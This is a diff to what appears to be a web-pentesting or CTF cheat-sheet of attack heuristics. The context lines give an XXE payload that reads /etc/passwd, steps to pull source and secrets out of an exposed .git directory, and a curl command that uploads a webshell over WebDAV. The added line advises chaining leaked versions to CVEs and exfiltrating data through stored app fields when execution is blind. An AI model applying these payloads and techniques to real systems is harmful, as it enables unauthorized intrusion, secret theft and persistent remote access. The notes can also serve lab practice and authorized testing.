@@ -36,6 +36,7 @@
 - endpoint parses XML (login/import/API) -> test XXE with `<!DOCTYPE x [<!ENTITY e SYSTEM "file:///etc/passwd">]>` and reference `&e;` in a reflected field; if parsed, the file content is echoed in the response
 - `.git/HEAD` returns 200 but `git clone` fails -> fetch `.git/refs/heads/master`, `.git/config`, and loose objects from `.git/objects/<sha[:2]>/<sha[2:]>`; zlib-decompress commit -> tree -> blob to recover `index.php` and secrets
 - page mentions WebDAV but `PUT /` returns 404/405 -> fuzz for hidden directories; `PROPFIND` returning `207 Multi-Status` and `OPTIONS` showing `DAV: 1,2` confirms WebDAV; upload webshell with `curl -T shell.php http://TARGET/<dir>/shell.php` (201 Created) even if `Allow` omits PUT
+- a version/build leaks in the page, header or error -> map version -> CVE -> chain before fuzzing; when execution is blind, exfiltrate through what the app stores (collection descriptions, redirect headers, DB tables) - [[references/lessons/2026-asean-starquest|case study]]
 
 ## Commands
 
